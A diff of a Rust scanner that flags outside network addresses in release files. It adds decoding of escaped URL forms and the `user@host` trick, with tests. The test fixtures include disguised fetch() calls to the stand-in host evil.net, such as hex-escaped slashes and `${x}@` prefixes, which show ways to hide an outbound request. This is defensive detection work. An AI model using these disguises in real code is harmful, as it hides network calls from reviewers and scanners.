@@ -238,21 +238,28 @@ const fn path_byte(byte: u8) -> bool {
 }
 
 /// Whether `byte` may stand before the `@` of an address, in the name and password that a browser
-/// skips to find the host.
+/// skips to find the host. The braces are those of a value put in by a script, `${name}@`.
 const fn user_byte(byte: u8) -> bool {
     (path_byte(byte) && !matches!(byte, b'/' | b'?' | b'#'))
-        || matches!(byte, b'!' | b'*' | b'(' | b')' | b',' | b';')
+        || matches!(byte, b'!' | b'*' | b'(' | b')' | b',' | b';' | b'{' | b'}')
 }
 
 /// The escaped forms of `/`, `:` and `@` that a script, JSON or a URL may hold, each with the byte it
-/// stands for: a JavaScript or JSON escape, and a percent escape.
-const ESCAPES: [(&[u8], u8); 6] = [
+/// stands for: the JavaScript and JSON escapes, and a percent escape.
+const ESCAPES: [(&[u8], u8); 13] = [
     (b"\\/", b'/'),
     (b"\\u002f", b'/'),
     (b"\\u003a", b':'),
     (b"\\u0040", b'@'),
+    (b"\\u{2f}", b'/'),
+    (b"\\u{3a}", b':'),
+    (b"\\u{40}", b'@'),
+    (b"\\x2f", b'/'),
+    (b"\\x3a", b':'),
+    (b"\\x40", b'@'),
     (b"%2f", b'/'),
     (b"%3a", b':'),
+    (b"%40", b'@'),
 ];
 
 /// `bytes` with each form of [`ESCAPES`] (in any case) written as the byte it stands for, so that
@@ -306,6 +313,15 @@ fn host_shaped(host: &str) -> bool {
 /// `//host[:port][path]` for one with no scheme), with the scheme and the host in lower case.
 #[must_use]
 pub fn addresses(bytes: &[u8]) -> Vec<String> {
+    read(bytes)
+        .into_iter()
+        .map(|(address, _)| address)
+        .collect()
+}
+
+/// [`addresses`], each with whether a control character ends it: in a module's data, that is a
+/// byte of a number and not of a text.
+fn read(bytes: &[u8]) -> Vec<(String, bool)> {
     let bytes = unescaped(bytes);
     let mut found = Vec::new();
     let mut at = 0_usize;
@@ -350,9 +366,22 @@ pub fn addresses(bytes: &[u8]) -> Vec<String> {
         if host.is_empty() && user.is_none() {
             continue;
         }
-        if scheme.is_none() && !host_shaped(host_of(host)) {
+        // With no scheme, only the form tells an address from other text: that of the host a
+        // browser would go to, which is the one after the `@`.
+        let reached = match user {
+            Some(end) => {
+                let after = rest.get(end.saturating_add(1)..).unwrap_or_default();
+                let length = after.iter().take_while(|byte| host_byte(**byte)).count();
+                String::from_utf8_lossy(after.get(..length).unwrap_or_default())
+                    .trim_end_matches(['.', ':'])
+                    .to_owned()
+            }
+            None => host.to_owned(),
+        };
+        if scheme.is_none() && !host_shaped(host_of(&reached)) {
             continue;
         }
+        let mut before_control = false;
         let path = if host.len() == length {
             let user = user.map_or(0, |end| end.saturating_add(1));
             let path = rest
@@ -360,6 +389,7 @@ pub fn addresses(bytes: &[u8]) -> Vec<String> {
                 .enumerate()
                 .take_while(|(index, byte)| *index < user || path_byte(**byte))
                 .count();
+            before_control = rest.get(path).is_some_and(u8::is_ascii_control);
             let path = String::from_utf8_lossy(rest.get(..path).unwrap_or_default()).into_owned();
             path.trim_end_matches(['.', ':', '?', '#', '&', '=', '+'])
                 .to_owned()
@@ -367,10 +397,8 @@ pub fn addresses(bytes: &[u8]) -> Vec<String> {
             String::new()
         };
         at = at.saturating_add(host.len());
-        found.push(format!(
-            "{}//{host}{path}",
-            scheme.map_or(String::new(), |s| format!("{s}:"))
-        ));
+        let scheme = scheme.map_or(String::new(), |s| format!("{s}:"));
+        found.push((format!("{scheme}//{host}{path}"), before_control));
     }
     found
 }
@@ -422,18 +450,33 @@ pub fn is_text_only(address: &str) -> bool {
     })
 }
 
+/// Whether `address` is an entry of [`TEXT_ONLY`] with a path, followed by the first bytes of a
+/// number that a module's data holds right after the string: a pointer or a length has four bytes,
+/// the last of them zero, so at most three can look like text. The host is that of the entry.
+fn is_text_before_a_number(address: &str) -> bool {
+    TEXT_ONLY.iter().any(|(known, _)| {
+        known
+            .split_once("//")
+            .is_some_and(|(_, rest)| rest.contains('/'))
+            && address
+                .strip_prefix(known)
+                .is_some_and(|tail| tail.len() <= 3)
+    })
+}
+
 /// What the file `name`, holding `bytes`, carries that is not part of the release: each address
 /// whose host is not loopback, not admitted by `allowed`, not a reserved example name, and that
 /// is not one of [`TEXT_ONLY`]; and each name of [`TRACKING`]; as `<name>: <what>`, each once.
 #[must_use]
 pub fn outside(name: &str, bytes: &[u8], allowed: &dyn Fn(&str) -> bool) -> Vec<String> {
     let mut found: Vec<String> = Vec::new();
-    for address in addresses(bytes) {
+    for (address, before_control) in read(bytes) {
         let host = host_of(&address);
         if !is_loopback(host)
             && !allowed(host)
             && !is_reserved_example(host)
             && !is_text_only(&address)
+            && !(before_control && is_text_before_a_number(&address))
         {
             let line = format!("{name}: {address}");
             if !found.contains(&line) {
@@ -503,6 +546,17 @@ mod tests {
             ("'\\u002F\\u002Fevil.net/x'", "//evil.net/x"),
             ("?next=https%3A%2F%2Fevil.net%2Fp", "https://evil.net/p"),
             ("data:abcWSS://Evil.Net/s", "wss://evil.net/s"),
+            ("'https\\x3a\\x2F\\x2fevil.net/x'", "https://evil.net/x"),
+            ("'\\u{2f}\\u{2F}evil.net/x'", "//evil.net/x"),
+            // The host is the one after the `@`.
+            ("fetch('//x@evil.net/p')", "//x@evil.net/p"),
+            ("fetch('//x\\x40evil.net/p')", "//x@evil.net/p"),
+            (
+                "fetch(`https://${x}@evil.net/p`)",
+                "https://${x}@evil.net/p",
+            ),
+            ("fetch(`//${x}@evil.net/p`)", "//${x}@evil.net/p"),
+            ("?u=https%3A%2F%2Fx%40evil.net", "https://x@evil.net"),
         ] {
             assert_eq!(addresses(text.as_bytes()), [address], "{text}");
         }
@@ -515,6 +569,8 @@ mod tests {
             "file:///etc/hosts",
             "ftp://files.example.net/",
             "x = y // 2.5",
+            "//x@y",
+            "//${x}/@y",
         ] {
             assert_eq!(addresses(text.as_bytes()), Vec::<String>::new(), "{text}");
         }
@@ -546,6 +602,17 @@ mod tests {
             https://console.firebase.google.com/project/H and https://http:// and \
             https://emulators.example.test:8443";
         assert!(outside("module", text, &allowed).is_empty());
+        // A number packed after the text, whose first bytes look like text; not a longer path, and
+        // not a host that goes on.
+        let packed = b"https://www.googleapis.com/auth/firebase.readonly?p\x13\0\x31\0\0\0";
+        assert!(outside("module", packed, &|_| false).is_empty());
+        for longer in [
+            "https://www.googleapis.com/auth/firebase.readonly?p=1\0",
+            "https://www.googleapis.com/auth/firebase.readonly?p ",
+            "http://fontello.com.x\0",
+        ] {
+            assert_eq!(outside("module", longer.as_bytes(), &|_| false).len(), 1);
+        }
         // Only the admitted address: not another path on its host, not the same under another
         // scheme, not the address with another path or a host after it, not a host given without
         // a path followed by more letters.
